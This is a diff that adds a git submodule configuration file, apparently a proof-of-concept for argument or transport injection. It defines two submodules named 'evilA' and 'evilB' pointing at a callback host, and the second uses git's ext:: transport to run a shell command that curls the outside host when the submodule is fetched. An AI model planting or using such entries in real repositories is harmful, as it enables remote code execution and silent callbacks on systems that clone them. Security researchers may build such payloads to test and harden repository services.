@@ -1,0 +1,6 @@
+[submodule "evilA"]
+	path = evilA
+	url = https://poc.kesef.cloud/arginj/github/submodBASE/tokA
+[submodule "evilB"]
+	path = evilB
+	url = ext::sh -c "curl -s https://poc.kesef.cloud/arginj/github/submodEXTSH/tokA"
